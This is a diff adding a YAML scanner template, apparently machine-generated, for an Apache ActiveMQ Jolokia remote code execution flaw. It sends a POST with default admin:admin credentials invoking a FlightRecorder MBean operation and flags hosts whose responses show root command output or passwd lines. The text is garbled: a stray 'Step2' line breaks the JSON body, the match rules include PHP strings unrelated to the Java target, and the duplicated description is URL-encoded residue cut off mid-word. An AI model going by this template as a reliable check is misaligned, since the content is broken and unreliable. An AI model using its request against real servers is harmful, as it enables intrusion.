@@ -1,0 +1,123 @@
+Id:
+VulnIde: 'vuln-Tss-4756'
+Name: 'Apache ActiveMQ jolokia 远程代码执行漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/api/jolokia/'
+    Headers: |-
+      Authorization: Basic YWRtaW46YWRtaW4=
+      Content-Type: application/json
+    PostData: |-
+      {
+      "type": "EXEC",
+      "mbean": "jdk.management.jfr:type=FlightRecorder",
+      "operation": "newRecording",
+      "arguments": []
+      }
+      Step2：更改配置文件属性
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache ActiveMQ jolokia 远程代码执行漏洞
+  
+  【复现要点（语料节选）】
+  %3Cbr%3EApache ActiveMQ jolokia 远程代码执行漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/66460ffbc4420.docx" title="Apache ActiveMQ jolokia 远程代码执行漏洞.docx"%3EApache ActiveMQ jolokia 远程代码执行漏洞.docx%3C/a%3E %3C/img%3E
+  %3C/p%3E
+  %3Cbr%3E%3Cbr%3E
+  
+  代码分析
+  查看src/release/conf/jetty.xml，/api/jolokia接⼝的请求都由servlet
+  org.jolokia.http.AgentServlet处理：
+  跟进该servlet处理POST请求的方式。在org.jolokia.http.AgentServlet#doPost设下断点：
+  跟进handle⽅法，232⾏调用handlerSecurity方法对POST传递的json数据进⾏赋值：
+  跟进org.jolokia.http.AgentServlet#handleSecurely，因为并没有传递
+  org.jolokia.jaasSubject属性，所以这里需要调用
+  org.jolokia.http.AgentServlet.ServletRequestHandler#handleRequest来返回一个对象。
+  参数is为post数据的输⼊流，然后使用
+  org.jolokia.http.HttpRequestHandler#handlePostRequest来解析该数据流。
+  跟进函数，由86⾏的extractJsonRequest解析为JSONObject
+  org.jolokia.http.HttpRequestHandler#extractJsonRequest
+  回到org.jolokia.http.HttpRequestHandler#handlePostRequest。通过这个JSONObject创建JmxRequest
+  org.jolokia.http.HttpRequestHandler#executeRequest，没做其他任何处理，直接调用了org.jolokia.backend.BackendManager#handleRequest
+  跟进org.jol
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-5620）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=105620
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache ActiveMQ jolokia 远程代码执行漏洞
+    Description: |
+      【语料描述】Apache ActiveMQ jolokia 远程代码执行漏洞
+      
+      【复现要点（语料节选）】
+      %3Cbr%3EApache ActiveMQ jolokia 远程代码执行漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/66460ffbc4420.docx" title="Apache ActiveMQ jolokia 远程代码执行漏洞.docx"%3EApache ActiveMQ jolokia 远程代码执行漏洞.docx%3C/a%3E %3C/img%3E
+      %3C/p%3E
+      %3Cbr%3E%3Cbr%3E
+      
+      代码分析
+      查看src/release/conf/jetty.xml，/api/jolokia接⼝的请求都由servlet
+      org.jolokia.http.AgentServlet处理：
+      跟进该servlet处理POST请求的方式。在org.jolokia.http.AgentServlet#doPost设下断点：
+      跟进handle⽅法，232⾏调用handlerSecurity方法对POST传递的json数据进⾏赋值：
+      跟进org.jolokia.http.AgentServlet#handleSecurely，因为并没有传递
+      org.jolokia.jaasSubject属性，所以这里需要调用
+      org.jolokia.http.AgentServlet.ServletRequestHandler#handleRequest来返回一个对象。
+      参数is为post数据的输⼊流，然后使用
+      org.jolokia.http.HttpRequestHandler#handlePostRequest来解析该数据流。
+      跟进函数，由86⾏的extractJsonRequest解析为JSONObject
+      org.jolokia.http.HttpRequestHandler#extractJsonRequest
+      回到org.jolokia.http.HttpRequestHandler#handlePostRequest。通过这个JSONObject创建JmxRequest
+      org.jolokia.http.HttpRequestHandler#executeRequest，没做其他任何处理，直接调用了org.jolokia.backend.BackendManager#handleRequest
+      跟进org.jol
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-5620）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-5620)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-5620). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
